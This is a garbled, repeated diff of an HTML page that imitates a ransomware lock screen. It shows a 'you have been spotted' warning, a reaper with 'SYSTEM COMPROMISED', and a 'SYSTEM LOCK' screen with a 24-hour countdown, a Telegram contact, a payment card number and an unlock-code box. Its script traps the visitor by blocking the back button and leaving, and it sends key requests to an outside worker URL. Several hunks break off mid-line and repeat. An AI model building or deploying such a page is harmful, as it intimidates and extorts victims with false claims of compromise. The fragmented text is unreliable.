@@ -35,15 +35,35 @@
     .eye-svg { width: 80px; height: 42px; display: block; }
     .title { font-size: clamp(20px, 5.5vw, 32px); font-weight: bold; letter-spacing: 2px; }
 
-    .reaper-screen { background: #780000; justify-content: center; align-items: center; padding: 12px 6px; border-radius: 6px; }
-    .reaper-wrap { width: 100%; display: flex; justify-content: center; align-items: center; overflow: hidden; }
+    .reaper-screen {
+      background: #780000;
+      justify-content: center;
+      align-items: center;
+      padding: 14px 8px;
+      border-radius: 6px;
+    }
+    .reaper-wrap {
+      width: 100%;
+      display: flex;
+      flex-direction: column;
+      justify-content: center;
+      align-items: center;
+      gap: 14px;
+    }
     .reaper {
       white-space: pre;
       text-align: left;
       color: #fff;
       font-weight: bold;
-      line-height: 0.96;
-      font-size: clamp(10px, 2.9vw, 24px);
+      line-height: 0.95;
+      font-size: clamp(7.5px, 2.25vw, 18px);
+      max-width: 100%;
+    }
+    .reaper-label {
+      font-size: clamp(18px, 5vw, 28px);
+      font-weight: bold;
+      letter-spacing: 3px;
+      color: #ffe4e6;
     }
 
     .lock-screen { justify-content: center; padding: 12px 6px; }
@@ -126,64 +146,7 @@
     </div>
     <div class="spotted-center">
       <svg class="eye-svg" viewBox="0 0 80 42" fill="none">
-        <path d="M4 21 C18 5, 62 5, 76 21 C62 37, 18 37, 4 21 Z" stroke="#fff" stroke-width="3"/>
-        <circle cx="40" cy="21" r="10" stroke="#fff" stroke-width="3"/>
-        <circle cx="40" cy="21" r="4" fill="#fff"/>
-      </svg>
-      <div class="title">ВАС ЗАМЕТИЛИ</div>
-    </div>
-    <div></div>
-  </section>
-
-  <section id="s2" class="screen reaper-screen">
-    <div class="reaper-wrap">
-      <pre class="reaper">                ...
-               ;::::;
-             ;::::; :;
-           ;:::::'   :;
-          ;:::::;     ;.
-         ,:::::'       ;           OOO\
-         ::::::;       ;          OOOOO\
-         ;:::::;       ;         OOOOOOOO
-        ,;::::::;     ;'         / OOOOOOO
-      ;:::::::::. ,,,;.         /  / DOOOOOO
-    .';:::::::::::::::::;,     /  /     DOOOO
-   ,::::::;::::::;;;;::::;,   /  /        DOOO
-  ;::::::'::::::;;;::::: ,#/  /          DOOO
-  ::::::::;::::::;;::: ;::#  /            DOOO
-  :::::::::;:::::::: ;::::# /              DOO
-  ::::::::;:::::: ;::::::#/               DOO
-   ::::::::::;; ;:::::::::##                OO
-   :::::::::::;::::::::;:::#                OO
-   :::::::::::::::::;':;::#                O
-    :::::::::::::;' /  / :#
-     :::::::::::;'  /  /   `#</pre>
-    </div>
-  </section>
-
-  <section id="s3" class="screen lock-screen">
-    <div class="box">
-      <div class="title">SYSTEM LOCK</div>
-      <div class="sub">TG: @Donk_as</div>
-      <div id="countdown24h" class="timer">24:00:00</div>
-      <div class="card-info">карта: 487407003152</div>
-      <div><input id="unlockInput" type="text" placeholder="Enter code..." autocomplete="off" /></div>
-      <div class="actions">
-        <button id="getKeyBtn" type="button">Get Key</button>
-        <button id="unlockBtn" type="button">Unlock</button>
-      </div>
-      <div id="lockStatus" class="status">Attempts left: 3 | @Donk_as</div>
-    </div>
-  </section>
-
-  <section id="s4" class="screen well-done-screen">
-    <div class="well-done-box">WELL DONE</div>
-  </section>
-
-  <script>
-    const WORKER_URL = "https://yellow-dust-5.lbvb30571.workers.dev";
-    const BLOCKED_KEYS = new Set(["F5V0ndhabbv"]);
-    let currentScreen = 1, wrongTries =
+        <path d
 cd ~/spider-project && rm -f index.html.save && cat << 'EOF' > index.html
 <!DOCTYPE html>
 <html lang="en">
@@ -222,15 +185,35 @@ cd ~/spider-project && rm -f index.html.save && cat << 'EOF' > index.html
     .eye-svg { width: 80px; height: 42px; display: block; }
     .title { font-size: clamp(20px, 5.5vw, 32px); font-weight: bold; letter-spacing: 2px; }
 
-    .reaper-screen { background: #780000; justify-content: center; align-items: center; padding: 12px 6px; border-radius: 6px; }
-    .reaper-wrap { width: 100%; display: flex; justify-content: center; align-items: center; overflow: hidden; }
+    .reaper-screen {
+      background: #780000;
+      justify-content: center;
+      align-items: center;
+      padding: 14px 8px;
+      border-radius: 6px;
+    }
+    .reaper-wrap {
+      width: 100%;
+      display: flex;
+      flex-direction: column;
+      justify-content: center;
+      align-items: center;
+      gap: 14px;
+    }
     .reaper {
       white-space: pre;
       text-align: left;
       color: #fff;
       font-weight: bold;
-      line-height: 0.96;
-      font-size: clamp(10px, 2.9vw, 24px);
+      line-height: 0.95;
+      font-size: clamp(7.5px, 2.25vw, 18px);
+      max-width: 100%;
+    }
+    .reaper-label {
+      font-size: clamp(18px, 5vw, 28px);
+      font-weight: bold;
+      letter-spacing: 3px;
+      color: #ffe4e6;
     }
 
     .lock-screen { justify-content: center; padding: 12px 6px; }
@@ -345,6 +328,7 @@ cd ~/spider-project && rm -f index.html.save && cat << 'EOF' > index.html
    :::::::::::::::::;':;::#                O
     :::::::::::::;' /  / :#
      :::::::::::;'  /  /   `#</pre>
+      <div class="reaper-label">SYSTEM COMPROMISED</div>
     </div>
   </section>
 
@@ -392,7 +376,78 @@ cd ~/spider-project && rm -f index.html.save && cat << 'EOF' > index.html
 
     const timerEl = document.getElementById("countdown24h");
     setInterval(() => {
-      remainingSeconds = remainingSeconds > 0 ? remainingSeconds - 1 : 24 *
+      remainingSeconds = remainingSeconds > 0 ? remainingSeconds - 1 : 24 * 3600;
+      const h = String(Math.floor(remainingSeconds / 3600)).padStart(2, "0");
+      const m = String(Math.floor((remainingSeconds % 3600) / 60)).padStart(2, "0");
+      const s = String(remainingSeconds % 60).padStart(2, "0");
+      if (timerEl) timerEl.textContent = h + ":" + m + ":" + s;
+    }, 1000);
+
+    try {
+      history.pushState(null, "", location.href);
+      window.addEventListener("popstate", () => {
+        history.pushState(null, "", location.href);
+      });
+    } catch (_) {}
+
+    window.addEventListener("beforeunload", (e) => {
+      e.preventDefault();
+      e.returnValue = "";
+    });
+
+    async function requestNewKey() {
+      const status = document.getElementById("lockStatus");
+      const btn = document.getElementById("getKeyBtn");
+      if (!status) return;
+      if (btn) btn.disabled = true;
+      status.textContent = "Sending key to Telegram...";
+      try {
+        const res = await fetch(WORKER_URL, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({ action: "generate" })
+        });
+        const data = await res.json().catch(() => ({}));
+        if (data.sessionToken) sessionStorage.setItem("spiderLockToken", data.sessionToken);
+        status.textContent = (res.ok && data.ok !== false) ? "Key sent to Telegram!" : (data.error || "Worker error");
+      } catch (_) {
+        status.textContent = "Network error";
+      } finally {
+        if (btn) btn.disabled = false;
+      }
+    }
+
+    async function submitLockCode() {
+      const input = document.getElementById("unlockInput");
+      const status = document.getElementById("lockStatus");
+      if (!input || !status) return;
+      const code = input.value.trim();
+      input.value = "";
+      if (!code) return;
+
+      if (BLOCKED_KEYS.has(code)) {
+        wrongTries += 1;
+        const left = 3 - wrongTries;
+        if (wrongTries >= 3) {
+          status.textContent = "3/3 wrong attempts";
+          const unlockBtn = document.getElementById("unlockBtn");
+          if (unlockBtn) unlockBtn.disabled = true;
+        } else {
+          status.textContent = "Invalid code! Attempts left: " + left;
+        }
+        return;
+      }
+
+      const sessionToken = sessionStorage.getItem("spiderLockToken") || "";
+      status.textContent = "Checking code...";
+      try {
+        const res = await fetch(WORKER_URL, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({ action: "verify", code: code, sessionToken: sessionToken })
+        });
+        const data = await res.json().catch(() => ({}));
+        if (res.ok && (data.valid === true || data.
 cd ~/spider-project && rm -f index.html.save && cat << 'EOF' > index.html
 <!DOCTYPE html>
 <html lang="en">
@@ -431,15 +486,35 @@ cd ~/spider-project && rm -f index.html.save && cat << 'EOF' > index.html
     .eye-svg { width: 80px; height: 42px; display: block; }
     .title { font-size: clamp(20px, 5.5vw, 32px); font-weight: bold; letter-spacing: 2px; }
 
-    .reaper-screen { background: #780000; justify-content: center; align-items: center; padding: 12px 6px; border-radius: 6px; }
-    .reaper-wrap { width: 100%; display: flex; justify-content: center; align-items: center; overflow: hidden; }
+    .reaper-screen {
+      background: #780000;
+      justify-content: center;
+      align-items: center;
+      padding: 14px 8px;
+      border-radius: 6px;
+    }
+    .reaper-wrap {
+      width: 100%;
+      display: flex;
+      flex-direction: column;
+      justify-content: center;
+      align-items: center;
+      gap: 14px;
+    }
     .reaper {
       white-space: pre;
       text-align: left;
       color: #fff;
       font-weight: bold;
-      line-height: 0.96;
-      font-size: clamp(10px, 2.9vw, 24px);
+      line-height: 0.95;
+      font-size: clamp(7.5px, 2.25vw, 18px);
+      max-width: 100%;
+    }
+    .reaper-label {
+      font-size: clamp(18px, 5vw, 28px);
+      font-weight: bold;
+      letter-spacing: 3px;
+      color: #ffe4e6;
     }
 
     .lock-screen { justify-content: center; padding: 12px 6px; }
@@ -554,6 +629,7 @@ cd ~/spider-project && rm -f index.html.save && cat << 'EOF' > index.html
    :::::::::::::::::;':;::#                O
     :::::::::::::;' /  / :#
      :::::::::::;'  /  /   `#</pre>
+      <div class="reaper-label">SYSTEM COMPROMISED</div>
     </div>
   </section>
 
